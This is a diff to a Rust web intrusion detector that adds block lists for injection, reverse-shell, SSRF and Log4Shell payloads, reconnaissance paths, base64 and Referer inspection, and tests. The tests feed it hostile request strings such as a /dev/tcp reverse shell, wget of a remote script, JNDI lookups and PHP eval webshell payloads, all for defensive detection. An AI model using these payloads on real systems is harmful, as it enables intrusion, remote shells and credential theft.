@@ -1,11 +1,19 @@
+use std::collections::HashMap;
 use std::net::IpAddr;
+use std::sync::Mutex;
 use std::time::Duration;
+
+use chrono::{DateTime, Utc};
 
 use ipnet::IpNet;
 
 use crate::detector::Detector;
 use crate::detectors::netkey::source_key;
-use crate::http_path::{decode_query, normalize_path_full, split_target, sql_canonical};
+use crate::detectors::payload_wave::PayloadWave;
+use crate::http_path::{
+    decode_query, decoded_base64_tokens, log_hex_to_percent, normalize_path_full, split_target,
+    sql_canonical,
+};
 use crate::models::{Action, DetectionSignal, EventType, NormalizedEvent};
 
 /// Default prefix paths (`starts_with` on the raw request target).
@@ -100,6 +108,51 @@ pub fn default_query_patterns() -> Vec<String> {
         "' or 1=1",
         // Reflected XSS.
         "<script",
+        // 2026-11-27 review (targeted, low-volume exploitation): payload
+        // classes the lists above missed — server-side template injection
+        // probes, command injection / reverse shells, SSRF to cloud
+        // metadata, obfuscated Log4Shell lookups, PHP code injection.
+        // (Traversal inside a parameter is `detect_traversal`'s job.)
+        "{{7*",
+        "${7*",
+        "#{7*",
+        "<%= 7*",
+        "__class__",
+        "__globals__",
+        "__subclasses__",
+        "/dev/tcp/",
+        "/bin/sh",
+        "/bin/bash",
+        "bash -i",
+        "bash -c",
+        "wget http",
+        "curl http",
+        "cmd.exe",
+        "base64_decode(",
+        "shell_exec(",
+        "passthru(",
+        "phpinfo()",
+        "<?php",
+        "<?=",
+        "169.254.169.254",
+        "metadata.google.internal",
+        "100.100.100.200",
+        "gopher://",
+        "dict://",
+        "ldap://",
+        "ldaps://",
+        "rmi://",
+        "${::-",
+        "${lower:",
+        "${upper:",
+        "${env:",
+        "${sys:",
+        // sqlmap boundary / column-count probes.
+        "order by 1-- ",
+        "order by 1000",
+        "(select (elt(",
+        "and (select ",
+        "pg_sleep(",
     ]
     .iter()
     .map(|s| s.to_string())
@@ -108,12 +161,156 @@ pub fn default_query_patterns() -> Vec<String> {
 
 /// Default exact paths (path without query, trailing `/` ignored,
 /// case-insensitive): reconnaissance for exposed MCP / OpenAI-compatible LLM
-/// endpoints. Exact match only, so `/mcp-news` or `/blog/mcp` never match.
+/// endpoints, plus root-level stack-fingerprinting / secret files. Exact
+/// match only, so `/mcp-news` or `/blog/mcp` never match.
 /// Deliberately **not** included: `/.well-known/mcp` and `/llms.txt`
 /// (legitimate discovery files AI agents may fetch) and `/sse` (too generic).
 pub fn default_exact_paths() -> Vec<String> {
-    ["/mcp", "/api/mcp", "/v1/models"].iter().map(|s| s.to_string()).collect()
+    [
+        "/mcp",
+        "/api/mcp",
+        "/v1/models",
+        // 2026-11-27: stack fingerprinting and secret files that a targeted
+        // (low-noise) reconnaissance asks for before choosing an exploit.
+        // Root-level only and exact, so an application's own
+        // `/app/package.json` or `/docs/swagger.json` is not affected.
+        "/composer.json",
+        "/composer.lock",
+        "/package.json",
+        "/package-lock.json",
+        "/yarn.lock",
+        "/server-status",
+        "/server-info",
+        "/phpinfo.php",
+        "/info.php",
+        "/actuator/env",
+        "/actuator/heapdump",
+        "/sftp-config.json",
+        "/.vscode/sftp.json",
+        "/docker-compose.yml",
+        "/docker-compose.yaml",
+        "/terraform.tfstate",
+        "/wp-config.php.bak",
+        "/wp-config.php~",
+        "/wp-config.bak",
+        "/solr/admin/info/system",
+        "/_cat/indices",
+    ]
+    .iter()
+    .map(|s| s.to_string())
+    .collect()
 }
+
+/// Default upload directories in which a server-side script is never a
+/// legitimate request target (WordPress, Drupal, Magento media). A request
+/// for `/wp-content/uploads/2026/11/x.php` is either a probe for someone
+/// else's webshell or the use of a dropped one; both get a single-hit ban.
+pub fn default_upload_script_dirs() -> Vec<String> {
+    [
+        "/wp-content/uploads/",
+        "/sites/default/files/",
+        "/pub/media/",
+        // Magento SessionReaper-style chain: uploaded file, then a check for
+        // `/media/custom_options/quote/<x>/<y>/<n>index.php`.
+        "/media/custom_options/",
+    ]
+        .iter()
+        .map(|s| s.to_string())
+        .collect()
+}
+
+/// Script extensions checked inside `upload_script_dirs`.
+const UPLOAD_SCRIPT_EXTENSIONS: &[&str] = &[
+    ".php", ".php3", ".php4", ".php5", ".php7", ".php8", ".phtml", ".pht", ".phar", ".jsp",
+    ".jspx", ".asp", ".aspx",
+];
+
+/// Two-level traversal inside a query parameter (`?f=../../wp-config.php`,
+/// `?f=..\\..\\x`), looked for in the query only (raw and after one / two
+/// percent-decodes) when traversal detection is on. A `..` in the *path* is
+/// judged by whether it escapes the root instead.
+const QUERY_TRAVERSAL: &[&str] = &["../../", "..\\..\\"];
+
+/// Default **soft** reconnaissance paths (exact, like `exact_paths`):
+/// stack-fingerprinting files that a real visitor or a search engine rarely
+/// asks for, but a single request is no proof. Each distinct soft pattern
+/// a source hits within [`DEFAULT_SOFT_WINDOW_SECS`] is a weak signal
+/// (36 points); three distinct ones reach the scoring threshold (100) and
+/// ban the source for [`DEFAULT_SOFT_BAN_SECS`]. This is the low-noise,
+/// "look first, exploit later" reconnaissance of targeted (often
+/// tool- or LLM-driven) attacks, which never trips a rate threshold.
+pub fn default_soft_paths() -> Vec<String> {
+    [
+        // CMS version / install files
+        "/readme.html",
+        "/readme.txt",
+        "/license.txt",
+        "/changelog.txt",
+        "/changelog.md",
+        "/core/changelog.txt",
+        "/core/install.php",
+        "/core/misc/drupal.js",
+        "/magento_version",
+        "/administrator/manifests/files/joomla.xml",
+        "/wp-includes/wlwmanifest.xml",
+        // WordPress user enumeration (collection, not a single user page)
+        "/wp-json/wp/v2/users",
+        // API description / framework introspection
+        "/swagger.json",
+        "/swagger.yaml",
+        "/swagger-ui.html",
+        "/swagger-ui",
+        "/swagger",
+        "/openapi.json",
+        "/openapi.yaml",
+        "/api-docs",
+        "/v2/api-docs",
+        "/v3/api-docs",
+        "/api/swagger.json",
+        "/graphiql",
+        "/actuator",
+        "/actuator/health",
+        "/actuator/info",
+        "/api/v1/status",
+        // web server / platform config files
+        "/.htaccess",
+        "/web.config",
+        "/crossdomain.xml",
+        "/elmah.axd",
+        "/trace.axd",
+    ]
+    .iter()
+    .map(|s| s.to_string())
+    .collect()
+}
+
+/// Default soft query patterns: case-insensitive substrings of `&` + the
+/// percent-decoded query, so `&author=` anchors a parameter name
+/// (`?author=1`, but not `?post_author=1`).
+pub fn default_soft_query_patterns() -> Vec<String> {
+    ["rest_route=/wp/v2/users", "&author=", "&xdebug_session_start=", "&phpinfo="]
+        .iter()
+        .map(|s| s.to_string())
+        .collect()
+}
+
+/// Soft tier: how long a source's distinct soft hits are remembered
+/// (= scoring's default accumulation window).
+pub const DEFAULT_SOFT_WINDOW_SECS: u64 = 1800;
+/// Ban asked for by soft signals once they add up (24 h).
+pub const DEFAULT_SOFT_BAN_SECS: u64 = 86_400;
+/// Severity / confidence of one soft hit: 40 × 0.9 = 36 points.
+const SOFT_SEVERITY: u8 = 40;
+const SOFT_CONFIDENCE: f32 = 0.9;
+/// Sources tracked by the soft tier at most.
+const SOFT_MAX_SOURCES: usize = 100_000;
+
+/// Soft-tier memory: per source, (start of its window, soft pattern ids hit).
+type SoftSeen = HashMap<IpNet, (DateTime<Utc>, Vec<u16>)>;
+
+/// Referer prefixes a browser can send; a Referer outside these is set by a
+/// tool and is checked for payloads.
+const BROWSER_REFERER_SCHEMES: &[&str] = &["http://", "https://", "android-app://"];
 
 pub use crate::http_path::percent_decode;
 
@@ -146,6 +343,8 @@ pub struct PathProbeDetector {
     query_patterns_folded: Vec<String>,
     /// Lower-cased exact paths without trailing `/`.
     exact_paths: Vec<String>,
+    /// Lower-cased upload directories where a script request is a probe.
+    upload_script_dirs: Vec<String>,
     /// Flag a `..` that escapes the document root.
     detect_traversal: bool,
     ban_duration: Duration,
@@ -154,6 +353,20 @@ pub struct PathProbeDetector {
     query_ban_duration: Duration,
     /// IPv6 ban prefix (128 = per address, the default here).
     ipv6_prefix: u8,
+    /// Look for payloads inside base64 tokens of the query and the path.
+    inspect_base64: bool,
+    /// Look for payloads in a non-URL `Referer` (metadata `referer`).
+    inspect_referer: bool,
+    /// Lower-cased soft exact paths (no trailing `/`).
+    soft_paths: Vec<String>,
+    /// Lower-cased soft query substrings (matched on `&` + decoded query).
+    soft_query_patterns: Vec<String>,
+    soft_window: Duration,
+    soft_ban_duration: Duration,
+    /// Per source: (first hit of the current window, soft pattern ids seen).
+    soft_seen: Mutex<SoftSeen>,
+    /// Optional under-attack state fed by payload hits.
+    payload_wave: Option<PayloadWave>,
 }
 
 impl PathProbeDetector {
@@ -167,6 +380,13 @@ impl PathProbeDetector {
                 default_exact_paths(),
             )
             .with_traversal_detection(true)
+            .with_upload_script_dirs(default_upload_script_dirs())
+            .with_soft_tier(
+                default_soft_paths(),
+                default_soft_query_patterns(),
+                Duration::from_secs(DEFAULT_SOFT_WINDOW_SECS),
+                Duration::from_secs(DEFAULT_SOFT_BAN_SECS),
+            )
             .with_query_ban_duration(Duration::from_secs(DEFAULT_QUERY_BAN_SECS))
     }
 
@@ -181,10 +401,19 @@ impl PathProbeDetector {
             query_patterns: Vec::new(),
             query_patterns_folded: Vec::new(),
             exact_paths: Vec::new(),
+            upload_script_dirs: Vec::new(),
             detect_traversal: false,
             ban_duration,
             query_ban_duration: ban_duration,
             ipv6_prefix: 128,
+            inspect_base64: true,
+            inspect_referer: true,
+            soft_paths: Vec::new(),
+            soft_query_patterns: Vec::new(),
+            soft_window: Duration::from_secs(DEFAULT_SOFT_WINDOW_SECS),
+            soft_ban_duration: Duration::from_secs(DEFAULT_SOFT_BAN_SECS),
+            soft_seen: Mutex::new(HashMap::new()),
+            payload_wave: None,
         }
     }
 
@@ -230,6 +459,42 @@ impl PathProbeDetector {
         self
     }
 
+    /// Directories (matched anywhere in the normalised path,
+    /// case-insensitive) in which a request for a server-side script is a
+    /// probe; empty = off. See [`default_upload_script_dirs`].
+    pub fn with_upload_script_dirs(mut self, dirs: Vec<String>) -> Self {
+        let mut out: Vec<String> = Vec::with_capacity(dirs.len());
+        for d in dirs {
+            let d = d.trim().to_lowercase();
+            if !d.is_empty() && !out.contains(&d) {
+                out.push(d);
+            }
+        }
+        self.upload_script_dirs = out;
+        self
+    }
+
+    /// Script inside an upload directory (lower-cased normalised path).
+    fn upload_script_match(&self, path_lc: &str) -> Option<&str> {
+        // `x.php/extra` (PATH_INFO) executes x.php as well.
+        let is_script = path_lc.split('/').any(|seg| {
+            UPLOAD_SCRIPT_EXTENSIONS.iter().any(|ext| seg.ends_with(ext) && seg.len() > ext.len())
+        });
+        if !is_script {
+            return None;
+        }
+        self.upload_script_dirs.iter().map(String::as_str).find(|d| {
+            path_lc.find(d).is_some_and(|pos| {
+                let after = &path_lc[pos + d.len()..];
+                after.split('/').any(|seg| {
+                    UPLOAD_SCRIPT_EXTENSIONS
+                        .iter()
+                        .any(|ext| seg.ends_with(ext) && seg.len() > ext.len())
+                })
+            })
+        })
+    }
+
     /// Ban for a `query_patterns` match (see [`DEFAULT_QUERY_BAN_SECS`]).
     pub fn with_query_ban_duration(mut self, d: Duration) -> Self {
         self.query_ban_duration = d;
@@ -240,6 +505,151 @@ impl PathProbeDetector {
     pub fn with_ipv6_prefix(mut self, prefix: u8) -> Self {
         self.ipv6_prefix = prefix;
         self
+    }
+
+    /// Decode base64 tokens of the query / path and match payload patterns
+    /// on the decoded text (default on). Never flags base64 by itself.
+    pub fn with_base64_inspection(mut self, on: bool) -> Self {
+        self.inspect_base64 = on;
+        self
+    }
+
+    /// Match payload patterns in a `Referer` that is not a browser URL
+    /// (default on; needs a parser filling metadata `referer`).
+    pub fn with_referer_inspection(mut self, on: bool) -> Self {
+        self.inspect_referer = on;
+        self
+    }
+
+    /// Soft reconnaissance tier (empty lists = off), see
+    /// [`default_soft_paths`].
+    pub fn with_soft_tier(
+        mut self,
+        paths: Vec<String>,
+        query_patterns: Vec<String>,
+        window: Duration,
+        ban: Duration,
+    ) -> Self {
+        let mut sp: Vec<String> = Vec::new();
+        for p in paths {
+            let p = p.trim().to_lowercase();
+            let t = p.trim_end_matches('/');
+            let t = if t.is_empty() { "/".to_string() } else { t.to_string() };
+            if !p.is_empty() && !sp.contains(&t) {
+                sp.push(t);
+            }
+        }
+        let mut sq: Vec<String> = Vec::new();
+        for q in query_patterns {
+            let q = q.trim().to_lowercase();
+            if !q.is_empty() && !sq.contains(&q) {
+                sq.push(q);
+            }
+        }
+        self.soft_paths = sp;
+        self.soft_query_patterns = sq;
+        self.soft_window = window;
+        self.soft_ban_duration = ban;
+        self
+    }
+
+    /// Feed payload hits into an under-attack state (see
+    /// [`crate::detectors::payload_wave`]).
+    pub fn with_payload_wave(mut self, wave: Option<PayloadWave>) -> Self {
+        self.payload_wave = wave;
+        self
+    }
+
+    /// Payload patterns in a free text treated like a query string (raw,
+    /// decoded once / twice, SQL-folded, traversal, base64-decoded tokens).
+    /// Returns (kind, pattern).
+    fn payload_match(&self, text: &str) -> Option<(&'static str, String)> {
+        if text.is_empty() || (self.query_patterns.is_empty() && !self.detect_traversal) {
+            return None;
+        }
+        let raw = text.to_lowercase();
+        let once = percent_decode(&raw).to_lowercase();
+        let twice = percent_decode(&once).to_lowercase();
+        if self.detect_traversal {
+            if let Some(t) = QUERY_TRAVERSAL
+                .iter()
+                .find(|t| raw.contains(**t) || once.contains(**t) || twice.contains(**t))
+            {
+                return Some(("query pattern", t.to_string()));
+            }
+        }
+        let folded = sql_canonical(&decode_query(&decode_query(text)));
+        if let Some(m) = self.query_pattern_match(&[&raw, &once, &twice], &[&folded]) {
+            return Some(("query pattern", m));
+        }
+        if self.inspect_base64 {
+            if let Some(m) = self.base64_payload(&percent_decode(text)) {
+                return Some(("base64 payload", m));
+            }
+        }
+        None
+    }
+
+    /// A payload inside a base64 token of `text` (case preserved).
+    fn base64_payload(&self, text: &str) -> Option<String> {
+        for decoded in decoded_base64_tokens(text) {
+            let lc = decoded.to_lowercase();
+            if self.detect_traversal {
+                if let Some(t) = QUERY_TRAVERSAL.iter().find(|t| lc.contains(**t)) {
+                    return Some(t.to_string());
+                }
+            }
+            let folded = sql_canonical(&lc);
+            if let Some(m) = self.query_pattern_match(&[&lc], &[&folded]) {
+                return Some(m);
+            }
+        }
+        None
+    }
+
+    /// Soft pattern id hit by `target`, if any.
+    fn soft_match(&self, target: &str) -> Option<(u16, String)> {
+        if self.soft_paths.is_empty() && self.soft_query_patterns.is_empty() {
+            return None;
+        }
+        let once = normalize_path_full(target, 1);
+        let lc = once.path.to_lowercase();
+        let t = lc.trim_end_matches('/');
+        let norm = if t.is_empty() { "/" } else { t };
+        if let Some(i) = self.soft_paths.iter().position(|p| p == norm) {
+            return Some((i as u16, self.soft_paths[i].clone()));
+        }
+        let (_, query) = split_target(target);
+        if !query.is_empty() && !self.soft_query_patterns.is_empty() {
+            let q = format!("&{}", decode_query(query).to_lowercase());
+            if let Some(i) = self.soft_query_patterns.iter().position(|p| q.contains(p.as_str())) {
+                let id = (self.soft_paths.len() + i) as u16;
+                return Some((id, self.soft_query_patterns[i].clone()));
+            }
+        }
+        None
+    }
+
+    /// Record a soft hit; `Some(distinct hits so far)` when it is new for
+    /// this source in the current window.
+    fn soft_record(&self, key: IpNet, id: u16, now: DateTime<Utc>) -> Option<usize> {
+        let window = chrono::Duration::from_std(self.soft_window).unwrap_or(chrono::Duration::zero());
+        let mut seen = self.soft_seen.lock().ok()?;
+        if seen.len() >= SOFT_MAX_SOURCES && !seen.contains_key(&key) {
+            seen.retain(|_, (t, _)| now - *t < window);
+            if seen.len() >= SOFT_MAX_SOURCES {
+                return None;
+            }
+        }
+        let entry = seen.entry(key).or_insert_with(|| (now, Vec::new()));
+        if now - entry.0 >= window {
+            *entry = (now, Vec::new());
+        }
+        if entry.1.contains(&id) {
+            return None;
+        }
+        entry.1.push(id);
+        Some(entry.1.len())
     }
 
     fn compute_evidence_hash(ip: &IpAddr, path: &str) -> [u8; 32] {
@@ -297,6 +707,8 @@ impl PathProbeDetector {
 
     /// Which pattern (and of which kind) matched the request target.
     fn match_target(&self, target: &str) -> Option<(&'static str, String)> {
+        // nginx logs a raw `"` or `\` as `\x22` / `\x5C`.
+        let target = &*log_hex_to_percent(target);
         let once = normalize_path_full(target, 1);
         if let Some(p) = self
             .matches_probe_path(target)
@@ -307,6 +719,7 @@ impl PathProbeDetector {
         if self.segment_paths.is_empty()
             && self.query_patterns.is_empty()
             && self.exact_paths.is_empty()
+            && self.upload_script_dirs.is_empty()
             && !self.detect_traversal
         {
             return None;
@@ -338,6 +751,13 @@ impl PathProbeDetector {
                 }
             }
         }
+        if !self.upload_script_dirs.is_empty() {
+            for hay in [Some(&once_lc), twice_lc.as_ref()].into_iter().flatten() {
+                if let Some(d) = self.upload_script_match(hay) {
+                    return Some(("script in upload directory", d.to_string()));
+                }
+            }
+        }
         if self.detect_traversal
             && (once.escapes_root || twice.as_ref().is_some_and(|t| t.escapes_root))
         {
@@ -359,11 +779,28 @@ impl PathProbeDetector {
                 q_once = percent_decode(&q_raw).to_lowercase();
                 q_twice = percent_decode(&q_once).to_lowercase();
                 q_folded = sql_canonical(&decode_query(&decode_query(query)));
+                if self.detect_traversal {
+                    if let Some(t) = QUERY_TRAVERSAL.iter().find(|t| {
+                        q_raw.contains(**t) || q_once.contains(**t) || q_twice.contains(**t)
+                    }) {
+                        return Some(("query pattern", t.to_string()));
+                    }
+                }
                 plain.extend([q_raw.as_str(), q_once.as_str(), q_twice.as_str()]);
                 folded.push(q_folded.as_str());
             }
             if let Some(m) = self.query_pattern_match(&plain, &folded) {
                 return Some(("query pattern", m));
+            }
+            if self.inspect_base64 {
+                let path_dec = percent_decode(raw_path);
+                let query_dec = percent_decode(query);
+                if let Some(m) = self
+                    .base64_payload(&query_dec)
+                    .or_else(|| self.base64_payload(&path_dec))
+                {
+                    return Some(("base64 payload", m));
+                }
             }
         }
         None
@@ -388,19 +825,63 @@ impl Detector for PathProbeDetector {
             EventType::HttpRequest | EventType::Http4xx | EventType::Http5xx => {}
             _ => return None,
         }
+        if let Some(w) = &self.payload_wave {
+            w.tick(event.timestamp);
+        }
 
         let request_path = event.metadata.get("path")?;
-        let (kind, matched) = self.match_target(request_path)?;
-
         let ip = event.source_ip;
         let subject: IpNet = source_key(ip, self.ipv6_prefix);
+
+        let hit = self.match_target(request_path).or_else(|| {
+            if !self.inspect_referer {
+                return None;
+            }
+            let r = event.metadata.get("referer")?;
+            let lc = r.trim_start().to_ascii_lowercase();
+            if BROWSER_REFERER_SCHEMES.iter().any(|s| lc.starts_with(s)) {
+                return None;
+            }
+            self.payload_match(&log_hex_to_percent(r))
+                .map(|(_, m)| ("referer payload", m))
+        });
+
+        let Some((kind, matched)) = hit else {
+            // Soft reconnaissance tier.
+            let (id, pat) = self.soft_match(request_path)?;
+            let n = self.soft_record(subject, id, event.timestamp)?;
+            let reason = format!(
+                "Path probe: reconnaissance '{pat}' from {ip} ({n} distinct in {} min)",
+                self.soft_window.as_secs() / 60
+            );
+            return Some(DetectionSignal {
+                source_ip: subject,
+                severity: SOFT_SEVERITY,
+                confidence: SOFT_CONFIDENCE,
+                evidence_hash: Self::compute_evidence_hash(&ip, &format!("soft:{pat}")),
+                reason,
+                suggested_action: Action::Ban(self.soft_ban_duration),
+                detector_name: self.name().to_string(),
+                timestamp: event.timestamp,
+            });
+        };
+
+        let is_payload = matches!(
+            kind,
+            "query pattern" | "base64 payload" | "referer payload" | "path traversal"
+        );
+        if is_payload {
+            if let Some(w) = &self.payload_wave {
+                w.record(ip, event.timestamp);
+            }
+        }
         let reason = if kind == "path" {
             format!("Path probe: request to suspicious path '{}' from {}", matched, ip)
         } else {
             format!("Path probe: {kind} '{}' matched in request from {}", matched, ip)
         };
         let evidence_hash = Self::compute_evidence_hash(&ip, &matched);
-        let ban = if kind == "query pattern" {
+        let ban = if matches!(kind, "query pattern" | "base64 payload" | "referer payload") {
             self.query_ban_duration
         } else {
             self.ban_duration
@@ -1018,5 +1499,187 @@ mod tests {
         // Multi-byte input must not panic.
         let det = PathProbeDetector::new();
         assert!(hit(&det, "/zażółć/gęślą?q=jaźń").is_none());
+    }
+
+    // --- 2026-11-27: targeted-exploitation patterns ---
+
+    fn ev(path: &str) -> NormalizedEvent {
+        let mut metadata = std::collections::HashMap::new();
+        metadata.insert("path".to_string(), path.to_string());
+        NormalizedEvent {
+            timestamp: chrono::Utc::now(),
+            source_ip: "100.64.7.7".parse().unwrap(),
+            event_type: EventType::HttpRequest,
+            source_name: "nginx".into(),
+            raw_line: String::new(),
+            metadata,
+        }
+    }
+
+    #[test]
+    fn targeted_payloads_are_flagged() {
+        let d = PathProbeDetector::new();
+        for p in [
+            "/download.php?f=..%2f..%2fwp-config.php",
+            "/download.php?f=%252e%252e%252f%252e%252e%252fconfig",
+            "/view?file=..%5C..%5Cboot",
+            "/page?name={{7*7}}",
+            "/page?name=%24%7B7*7%7D",
+            "/x?t={{''.__class__.__mro__}}",
+            "/ping?host=127.0.0.1;bash+-i+>%26+/dev/tcp/100.64.0.1/4444",
+            "/ping?host=1%7Cwget+http://100.64.0.1/a.sh",
+            "/ping?host=$(curl%20http://100.64.0.1/a)",
+            "/fetch?url=http://169.254.169.254/latest/meta-data/",
+            "/fetch?url=gopher://127.0.0.1:6379/_x",
+            "/?x=${${::-j}${::-n}${::-d}${::-i}:${lower:l}dap://h/a}",
+            "/?x=%24%7Benv%3AAWS_SECRET%7D",
+            "/index.php?c=%3C%3Fphp+system($_GET[1])%3B",
+            "/index.php?id=1+UNION%23foo%0ASELECT+NULL,NULL",
+            "/index.php?id=1'+UNION--+x%0AALL+SELECT+1",
+            "/photo/23?lang=pl'+ORDER+BY+1--+-",
+            "/photo/23?lang=pl%27%20ORDER%20BY%201000--%20-",
+            r"/s?q=x\x22 or \x221\x22=\x221",
+            "/composer.json",
+            "/package.json?v=1",
+            "/server-status/",
+            "/.vscode/sftp.json",
+            "/wp-content/uploads/2026/11/x.php",
+            "/wp-content/uploads/a.PHP?cmd=id",
+            "/wp-content/uploads/shell.phtml/extra",
+            "/sklep/pub/media/tmp/s.php",
+            "/sites/default/files/x.php5",
+            "/media/custom_options/quote/a/b/123index.php",
+            "/paypal/transparent/response/?<?=eval(base64_decode($_GET[0]))?>&r=1_2",
+            "/paypal/transparent/response/?%3C%3F%3Deval($_GET[0])%3F%3E",
+        ] {
+            assert!(d.process(&ev(p)).is_some(), "{p}");
+        }
+    }
+
+    #[test]
+    fn ordinary_requests_stay_clean() {
+        let d = PathProbeDetector::new();
+        for p in [
+            "/",
+            "/cgi-bin/koha/opac-search.pl?q=ccl%3Dsu%3A%22Museums%22&sort_by=relevance_dsc",
+            "/cgi-bin/koha/opac-search.pl?q=curl+i+http+w+praktyce",
+            "/cgi-bin/koha/opac-search.pl?q=order+by+10+monks",
+            "/catalogsearch/result/?q=bash+-+przewodnik",
+            "/?s=c%23+i+c%2B%2B",
+            "/app/package.json",
+            "/docs/composer.json",
+            "/wp-content/uploads/2026/11/photo.jpg",
+            "/wp-content/uploads/php-logo.png",
+            "/wp-content/plugins/x/y.php",
+            "/pub/media/catalog/product/a/b/ab.php.jpg",
+            "/img.php?src=../img/a.png",
+            "/wp-json/wp/v2/users/me",
+        ] {
+            assert!(d.process(&ev(p)).is_none(), "{p}");
+        }
+    }
+
+    // --- 2026-11-28: base64, referer, soft tier, payload wave ---
+
+    fn ev_full(ip: &str, path: &str, referer: Option<&str>, ts: chrono::DateTime<chrono::Utc>) -> NormalizedEvent {
+        let mut e = ev(path);
+        e.source_ip = ip.parse().unwrap();
+        e.timestamp = ts;
+        if let Some(r) = referer {
+            e.metadata.insert("referer".to_string(), r.to_string());
+        }
+        e
+    }
+
+    #[test]
+    fn base64_payloads_are_decoded_and_matched() {
+        let d = PathProbeDetector::new();
+        for p in [
+            "/?p=179&a=Li4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==&act=x",
+            "/index.php?file=data:text/plain;base64,PD9waHAgc3lzdGVtKCd3aG9hbWknKTs/Pg==",
+            // `' UNION ALL SELECT NULL--` in base64url
+            "/api?q=JyBVTklPTiBBTEwgU0VMRUNUIE5VTEwtLQ",
+        ] {
+            let s = d.process(&ev(p)).unwrap_or_else(|| panic!("{p}"));
+            assert!(s.reason.contains("base64 payload") || s.reason.contains("query pattern"), "{p}: {}", s.reason);
+        }
+        // Ordinary base64 is never a hit by itself.
+        for p in [
+            "/?_gl=1*18v5x5l*_ga*MTIzNDU2Nzg5LjE3MDAwMDAwMDA.*_ga_EXAMPLE0000*czE3MDAwMDAwMDAkbzEkZzEkdDE3MDAwMDAwOTMkajYwJGwwJGgw",
+            "/checkout/cart/add/uenc/aHR0cHM6Ly9zaG9wLmV4YW1wbGUub3JnL3Byb2R1Y3QuaHRtbA,,/product/7/",
+            "/oauth/callback?state=eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6IkpvaG4ifQ.sig",
+        ] {
+            assert!(d.process(&ev(p)).is_none(), "{p}");
+        }
+        let off = PathProbeDetector::new().with_base64_inspection(false);
+        assert!(off.process(&ev("/?a=Li4vLi4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA==")).is_none());
+    }
+
+    #[test]
+    fn tool_referers_are_checked_browser_referers_are_not() {
+        let d = PathProbeDetector::new();
+        let now = chrono::Utc::now();
+        for r in ["${jndi:ldap://100.64.0.1/a}", "'\"><script>alert(1)</script>", "1' AND (SELECT 1 FROM x)-- "] {
+            let s = d.process(&ev_full("100.64.9.1", "/", Some(r), now)).unwrap_or_else(|| panic!("{r}"));
+            assert!(s.reason.contains("referer payload"), "{}", s.reason);
+        }
+        // A real browser URL is never inspected (a third-party page must
+        // not be able to get its visitors banned).
+        for r in [
+            "https://evil.example/?x=${jndi:ldap://h/a}",
+            "http://search.example/?q=union+all+select",
+            "android-app://com.google.android.gm/",
+        ] {
+            assert!(d.process(&ev_full("100.64.9.1", "/", Some(r), now)).is_none(), "{r}");
+        }
+    }
+
+    #[test]
+    fn soft_recon_adds_up_to_a_ban_only_with_distinct_paths() {
+        let d = PathProbeDetector::new();
+        let now = chrono::Utc::now();
+        let w = |s: &DetectionSignal| (s.severity as f32 * s.confidence) as u32;
+        // Same soft path repeated: one signal.
+        let first = d.process(&ev_full("100.64.8.1", "/readme.html", None, now)).unwrap();
+        assert_eq!(w(&first), 36);
+        assert!(first.reason.contains("reconnaissance"));
+        assert!(d.process(&ev_full("100.64.8.1", "/readme.html", None, now)).is_none());
+        let a = d.process(&ev_full("100.64.8.1", "/?rest_route=/wp/v2/users&per_page=30", None, now)).unwrap();
+        let b = d.process(&ev_full("100.64.8.1", "/openapi.json", None, now)).unwrap();
+        assert!(w(&first) + w(&a) + w(&b) >= 100);
+        // Anchored parameter names; single user pages are not recon.
+        assert!(d.process(&ev_full("100.64.8.2", "/?post_author=1", None, now)).is_none());
+        assert!(d.process(&ev_full("100.64.8.2", "/wp-json/wp/v2/users/1", None, now)).is_none());
+        assert!(d.process(&ev_full("100.64.8.2", "/?author=2", None, now)).is_some());
+        // Window expiry resets the set.
+        let later = now + chrono::Duration::seconds(DEFAULT_SOFT_WINDOW_SECS as i64 + 1);
+        assert!(d.process(&ev_full("100.64.8.1", "/readme.html", None, later)).is_some());
+    }
+
+    #[test]
+    fn payload_hits_feed_the_wave() {
+        use crate::detectors::payload_wave::{PayloadWave, PayloadWaveConfig};
+        let dir = tempfile::tempdir().unwrap();
+        let flag = dir.path().join("wave");
+        let d = PathProbeDetector::new().with_payload_wave(Some(PayloadWave::new(PayloadWaveConfig {
+            min_sources: 3,
+            flag_file: Some(flag.clone()),
+            ..Default::default()
+        })));
+        let now = chrono::Utc::now();
+        for i in 1..=3 {
+            let p = "/photo/23?lang=pl%27%20ORDER%20BY%201--%20-";
+            assert!(d.process(&ev_full(&format!("100.64.{i}.5"), p, None, now)).is_some());
+        }
+        assert!(flag.exists());
+        // Soft recon and plain probes do not count as payloads.
+        let d2 = PathProbeDetector::new().with_payload_wave(Some(PayloadWave::new(PayloadWaveConfig {
+            min_sources: 2,
+            flag_file: Some(dir.path().join("wave2")),
+            ..Default::default()
+        })));
+        d2.process(&ev_full("100.64.1.5", "/readme.html", None, now));
+        d2.process(&ev_full("100.64.2.5", "/.env", None, now));
+        assert!(!dir.path().join("wave2").exists());
     }
 }
